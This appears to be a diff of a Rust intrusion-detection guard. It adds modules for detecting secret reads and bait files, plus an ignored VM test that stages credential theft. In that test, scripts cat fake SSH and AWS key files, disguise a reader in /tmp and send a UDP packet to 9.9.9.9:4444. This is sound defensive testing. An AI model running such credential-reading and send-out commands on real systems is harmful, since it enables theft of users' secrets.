@@ -4,6 +4,7 @@
 //! tells. It never stops a program, and it can't prove that a system is clean. Malware that has
 //! root can hide from it.
 
+pub mod bait;
 mod built;
 mod cause;
 pub(crate) mod code;
@@ -13,17 +14,22 @@ mod install;
 pub(crate) mod json;
 mod log;
 mod network;
+mod own;
+pub(crate) mod opens;
 pub(crate) mod programs;
+mod reads;
+mod secrets;
 pub(crate) mod shell;
 pub(crate) mod starts;
 pub(crate) mod startup;
+mod story;
 mod supply;
 mod watch;
 mod ways;
 mod weak;
 
 pub use cause::{Cause, FILE as CAUSES, Parent, boot, causes};
-pub use log::{findings, note, quiet, status};
+pub use log::{findings, note, numbered, quiet, status};
 pub use log::plain;
 pub(crate) use log::{short, write_private};
 
@@ -58,7 +64,7 @@ const SETTINGS: &str = "/etc/rasd/guard.conf";
 /// Seconds between looks for hidden processes.
 const SWEEP_EVERY: f64 = 30.0;
 /// Seconds between looks at who talks to the internet.
-const CONNECT_EVERY: f64 = 10.0;
+const CONNECT_EVERY: f64 = 2.0;
 /// Programs noted by the kernel that are remembered, to name those that talk and have ended.
 const RECENT: usize = 4096;
 /// The same for those that matter if they go on the network: from odd places, or compiled here.
@@ -262,12 +268,36 @@ impl Guard {
     }
 }
 
+/// Takes away what a test's guard wrote.
+#[cfg(test)]
+impl Drop for Guard {
+    fn drop(&mut self) {
+        if let Some(dir) = self.log.dir().parent().filter(|d| d.starts_with(std::env::temp_dir())) {
+            let _ = std::fs::remove_dir_all(dir);
+        }
+    }
+}
+
+/// Tells that a guard that should run can't, because something else holds its place.
+pub fn warn_blocked() {
+    let text = "The guard can't start, as another program holds the history that it writes. Stop that program".into();
+    say(&format!("Guard: {text}"));
+    notify(&Finding { ts: time::now(), check: "Guard".into(), text });
+}
+
 /// Shows a finding on the desktop, if there is one.
 pub(crate) fn notify(f: &Finding) {
     let text = log::short(&log::plain(&f.text), 300);
     // The text may be shown as markup.
     let text = text.replace('&', "&amp;").replace('<', "&lt;").replace('>', "&gt;");
-    let child = Command::new("notify-send")
+    let mut command = Command::new("notify-send");
+    if std::env::var_os("DBUS_SESSION_BUS_ADDRESS").is_none() {
+        // A system service doesn't get it, but it is always in the same place.
+        // SAFETY: this can't fail.
+        let uid = unsafe { libc::getuid() };
+        command.env("DBUS_SESSION_BUS_ADDRESS", format!("unix:path=/run/user/{uid}/bus"));
+    }
+    let child = command
         .args(["-a", "Rasd", "-u", "critical", "--", &format!("Rasd: {}", f.check), &text])
         .stdin(Stdio::null())
         .stdout(Stdio::null())
@@ -367,6 +397,7 @@ struct Run {
     recent: VecDeque<(u64, Suspect)>,
     notable: VecDeque<(u64, Suspect)>,
     builds: built::Builds,
+    reads: reads::Reads,
     /// The group of processes that the guard itself can see.
     space: Option<u64>,
     connections: connect::Connections,
@@ -377,6 +408,7 @@ struct Run {
     ways: ways::Ways,
     networks: network::Networks,
     spots: weak::Spots,
+    own: own::Own,
     sys: PathBuf,
     firmware: PathBuf,
     vet: PathBuf,
@@ -395,6 +427,7 @@ impl Run {
     fn new(g: Guard, watcher: Watcher, roots: Roots, dir: &Path) -> Self {
         Run {
             builds: built::Builds::new(&g),
+            reads: reads::Reads::new(&roots.kernel, &roots.home),
             g,
             watcher,
             places: startup::places(&roots.root, &roots.home).into_iter().map(|p| (p, Default::default())).collect(),
@@ -415,6 +448,7 @@ impl Run {
             containers: containers::Containers::new(&roots.docker, &roots.home),
             ways: Default::default(),
             networks: Default::default(),
+            own: Default::default(),
             spots: weak::Spots::new(&roots.root, &roots.home, dir),
             sys: roots.root.join("sys"),
             firmware: roots.root.join("sys/class/dmi/id"),
@@ -434,6 +468,7 @@ impl Run {
         programs::check_firmware(&mut self.g, &self.firmware);
         self.g.log.memory.set("state", "learned", "yes");
         self.g.learning = false;
+        self.own.started(&mut self.g);
         let (mut next_look, mut next_sweep, mut next_connect, mut next_ways) = (0.0, 0.0, 0.0, 0.0);
         while !self.g.stop.load(Ordering::Relaxed) {
             self.save();
@@ -452,10 +487,13 @@ impl Run {
                 next_look = now + 1.0;
                 self.g.look_for_ends();
                 self.look_at_programs();
+                self.reads.look(&mut self.g, self.space, &self.recent, &self.builds, 1);
                 self.supply.look(&mut self.g);
                 self.containers.look(&mut self.g);
                 self.ways.look_at_usb(&mut self.g, &self.sys);
                 self.look_at_stopped();
+                self.own.check_list(&mut self.g);
+                self.own.check_program(&mut self.g);
                 if self.spots.look(&mut self.g) {
                     // Nothing tells of a change in a folder that only root can look into.
                     for i in self.closed.clone() {
@@ -468,11 +506,13 @@ impl Run {
             if now >= next_ways {
                 next_ways = now + ways::EVERY;
                 self.ways.look(&mut self.g);
+                self.own.check_disguises(&mut self.g);
                 self.networks.look(&mut self.g);
             }
             if now >= next_connect {
                 next_connect = now + CONNECT_EVERY;
                 self.look_at_connections();
+                self.reads.look_at_talkers(&mut self.g, &self.recent);
             }
             if now >= next_sweep {
                 self.look_for_hidden();
@@ -480,6 +520,7 @@ impl Run {
                 next_sweep = now + if self.sweep.complete { SWEEP_EVERY } else { 1.0 };
             }
         }
+        self.own.stopped(&mut self.g);
         self.save();
     }
 
@@ -635,6 +676,7 @@ impl Run {
     fn look_at_programs(&mut self) {
         self.g.sees_connections = connect::sees(&self.kernel);
         let noted = self.look_at_noted();
+        self.own.kernel(&mut self.g, noted);
         self.builds.save(&mut self.g);
         if let Ok(pids) = programs::pids() {
             for (pid, exe) in self.poll.started(&pids) {
@@ -666,8 +708,8 @@ impl Run {
             false => "yours, running 1 s or longer; the rest needs rasd-setup",
         }
         .to_string();
-        if self.starts.missed > 0 {
-            text += &format!("; {} missed", self.starts.missed);
+        if self.starts.missed() > 0 {
+            text += &format!("; {} missed", self.starts.missed());
         }
         self.g.log.status(programs::STARTS, text);
     }
@@ -719,7 +761,11 @@ impl Run {
                     self.g.blaming(suspect.clone(), |g| install::check(g, &dir));
                 }
             }
+            let (pid, parent, exe) = (s.pid, s.parent, suspect.path.clone());
             self.recent.push_back((s.start, suspect));
+            if let Some(exe) = exe {
+                self.reads.saw_start(&mut self.g, pid, parent, &exe, &self.recent);
+            }
         }
         self.recent.drain(..self.recent.len().saturating_sub(RECENT));
         self.notable.drain(..self.notable.len().saturating_sub(NOTABLE));
@@ -758,10 +804,11 @@ impl Run {
         let noted = || self.recent.iter().rev().chain(self.notable.iter().rev());
         let path_of = |(pid, start): (i32, u64)| {
             // For a script this is the script, and not the shell that runs it.
-            let noted = noted().find(|r| (r.1.pid, r.0) == (pid, start)).map(|r| r.1.clone());
+            // A start of 0 stands for one that isn't known.
+            let noted = noted().find(|r| r.1.pid == pid && (start == 0 || r.0 == start)).map(|r| r.1.clone());
             let mut suspect = noted.unwrap_or(Suspect::of(pid));
             if suspect.path.is_none() {
-                suspect.path = programs::exe(pid).filter(|_| programs::is_same(pid, start));
+                suspect.path = programs::exe(pid).filter(|_| start == 0 || programs::is_same(pid, start));
             }
             suspect.path.is_some().then_some(suspect)
         };
@@ -847,6 +894,94 @@ impl Run {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    #[ignore]
+    fn places_the_bait() {
+        if let Some(home) = std::env::var_os("BAIT_HOME") {
+            bait::place(Path::new(&home)).unwrap();
+        }
+    }
+
+    #[test]
+    #[ignore]
+    fn sends_something() {
+        if std::env::var_os("SEND").is_some() {
+            let socket = std::net::UdpSocket::bind("0.0.0.0:0").unwrap();
+            socket.send_to(b"x", "9.9.9.9:4444").unwrap();
+            std::thread::sleep(Duration::from_secs(3));
+        }
+    }
+
+    /// The whole way from the kernel to a finding. Needs root and a network that goes nowhere:
+    /// `tests/vm.sh` runs it in a virtual machine. Nothing here is harmful: the keys are made up,
+    /// and what reads them only says where it was.
+    #[test]
+    #[ignore]
+    fn kernel_tells_of_theft() {
+        static STOP: AtomicBool = AtomicBool::new(false);
+        let top = Path::new("/tmp/theft");
+        let [home, root] = ["home", "root"].map(|d| top.join(d));
+        // Not under `/tmp`, where a test's guard takes its records away with it.
+        let dir = PathBuf::from("/run/theft-data");
+        for d in [&home.join(".ssh"), &home.join(".aws"), &root, &dir.join("guard")] {
+            fs::create_dir_all(d).unwrap();
+        }
+        // As if it had learned long ago what is usual here.
+        fs::write(dir.join("guard/known"), "state\treading\t999999\nstate\tlearned\tyes\nstate\tconnections\t999999\n").unwrap();
+        fs::write(home.join(".ssh/id_ed25519"), "made up").unwrap();
+        fs::write(home.join(".aws/credentials"), "made up").unwrap();
+        // Put in place by another program, as the guard would be told of its own reading here.
+        let me = std::env::current_exe().unwrap();
+        assert!(Command::new(me).arg("guard::tests::places_the_bait").args(["--ignored", "--exact"]).env("BAIT_HOME", &home).status().unwrap().success());
+        let kernel = PathBuf::from("/run/rasd-theft");
+        assert_eq!(crate::kernel::start(&kernel, 0).unwrap(), Vec::<String>::new());
+        let roots = Roots {
+            root,
+            home: home.clone(),
+            cache: home.join(".cache"),
+            kernel: kernel.clone(),
+            vet: top.join("vet"),
+            docker: Vec::new(),
+            notify: false,
+            online: false,
+        };
+        let guard = start(&dir, roots, &STOP).unwrap();
+        std::thread::sleep(Duration::from_secs(3));
+        let run = |name: &str, script: &str| {
+            let at = home.join(name);
+            fs::write(&at, script).unwrap();
+            // Not as a child of the test, as programs started from a terminal aren't.
+            let line = format!("sh {} >/dev/null 2>&1 &", at.display());
+            assert!(Command::new("sh").args(["-c", &line]).status().unwrap().success());
+            std::thread::sleep(Duration::from_secs(5));
+        };
+        let h = home.display();
+        // One key read by a tool is only noted.
+        run("one.sh", &format!("cat {h}/.ssh/id_ed25519; sleep 3\n"));
+        // Then two kinds, one key and a way out, a bait file, and a program in a temporary folder.
+        run("two.sh", &format!("cat {h}/.ssh/id_ed25519 {h}/.aws/credentials; sleep 3\n"));
+        run("out.sh", &format!("cat {h}/.ssh/id_ed25519; SEND=itself {} guard::tests::sends_something --ignored --exact --nocapture; sleep 4\n", std::env::current_exe().unwrap().display()));
+        run("bait.sh", &format!("cat {h}/.ssh/id_rsa.old; sleep 3\n"));
+        run("odd.sh", &format!("cp /bin/busybox /tmp/theft/cat; /tmp/theft/cat {h}/.aws/credentials; sleep 3\n"));
+        let me = std::env::current_exe().unwrap().display().to_string();
+        run("fork.sh", &format!("cp {me} /tmp/theft/forks; SEND=copy /tmp/theft/forks guard::tests::sends_something --ignored --exact\n"));
+        STOP.store(true, Ordering::Relaxed);
+        guard.join().unwrap();
+        let found: Vec<String> = findings(&dir).unwrap().into_iter().filter(|f| f.check == reads::CHECK).map(|f| f.text).collect();
+        let quiet: Vec<String> = quiet(&dir).unwrap().into_iter().filter(|f| f.check == reads::CHECK).map(|f| f.text).collect();
+        println!("found: {found:#?}\nnoted: {quiet:#?}");
+        let has = |parts: &[&str]| found.iter().any(|f| parts.iter().all(|p| f.contains(p)));
+        assert!(!has(&["one.sh"]));
+        assert!(has(&["two.sh read SSH keys", "cloud keys"]));
+        assert!(has(&["out.sh read SSH keys", "talks to 9.9.9.9:4444"]));
+        assert!(has(&["cat read .ssh/id_rsa.old, a fake key"]) || has(&["busybox read .ssh/id_rsa.old, a fake key"]));
+        assert!(has(&["/tmp/theft/cat", "read cloud keys"]));
+        assert!(quiet.iter().any(|q| q.contains("read SSH keys (.ssh/id_ed25519)")));
+        let all = findings(&dir).unwrap();
+        assert!(all.iter().any(|f| f.check == connect::CHECK && f.text.starts_with("/tmp/theft/forks") && f.text.contains("9.9.9.9:4444")), "{all:#?}");
+        crate::kernel::stop(&kernel).unwrap();
+    }
 
     #[test]
     fn weak_signs_stay_quiet() {
